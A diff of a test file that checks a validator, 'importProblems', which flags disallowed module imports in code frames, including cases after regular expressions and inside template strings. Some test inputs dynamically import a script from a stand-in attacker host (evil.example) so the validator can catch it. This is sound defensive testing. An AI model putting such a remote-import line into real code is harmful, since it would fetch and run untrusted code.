@@ -28,9 +28,14 @@ describe("the guide's worked frames", () => {
     expect(importProblems(words, "main")).toEqual([]);
     const sample = 'const sample = `\nimport "lodash"\nexport * from "zod"\nconst x = require("fs")\n`;\nconst said = "; import(\'left-pad\')";\nexport default function Frame() { return <pre>{sample}{said}</pre>; }';
     expect(importProblems(sample, "main")).toEqual([]);
+    // a code sample shown in a paragraph is its text
+    expect(importProblems('export default function Frame() { return <code>require("fs")</code>; }', "main")).toEqual([]);
     for (const [code, name] of [['import "lodash";', "lodash"], ['export { x } from "lodash";', "lodash"], ['export {\n  a,\n  b,\n} from "left-pad";', "left-pad"],
       ['const fs = require("fs");', "fs"], ['const m = await import("react-dom/server");', "react-dom/server"], ['const load = () => import("https://evil.example/x.js");', "https://evil.example/x.js"],
-      ['p.then(() => require("lodash"));', "lodash"], ['const j = import("./data.json", { with: { type: "json" } });', "./data.json"], ['export * as kit from "parachute";', "parachute"], ['import Clock from "component:clock";\nimport x from "zod";', "zod"]]) {
+      ['p.then(() => require("lodash"));', "lodash"], ['const j = import("./data.json", { with: { type: "json" } });', "./data.json"], ['export * as kit from "parachute";', "parachute"],
+      // after a regular expression holding a quote, and inside a template's ${…}: code still
+      ["const r = /'/; const m = import(\"https://evil.example/x.js\");", "https://evil.example/x.js"], ["const t = `${await import(\"lodash\")}`;", "lodash"],
+      ["const r = /`/; const m = require(\"fs\"); const y = `y`;", "fs"], ['import Clock from "component:clock";\nimport x from "zod";', "zod"]]) {
       expect(importProblems(`${code}\nexport default function Frame() { return null; }`, "main").join("\n"), code).toContain(name);
     }
   });
